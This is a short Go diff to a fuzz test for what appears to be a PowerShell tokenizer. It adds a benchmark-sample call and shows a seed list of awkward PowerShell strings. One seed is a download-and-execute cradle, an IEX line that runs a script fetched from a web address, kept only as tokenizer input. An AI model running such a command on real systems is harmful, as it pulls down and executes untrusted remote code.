@@ -449,6 +449,7 @@ func TestUnicodeSeparators(t *testing.T) {
 }
 
 func FuzzTokenize(f *testing.F) {
+	addBenchSamples(f)
 	for _, s := range []string{
 		"IEX (New-Object Net.WebClient).DownloadString('http://example.com/a.ps1')",
 		"\"a $(\"b $('c')\") `u{41}\"", "@'\nx\n'@", "@\"\n$x`r\n\"@", "$a[$b | foo]", "[char[]]$a[0]", "${a`}b}", "\xff'",
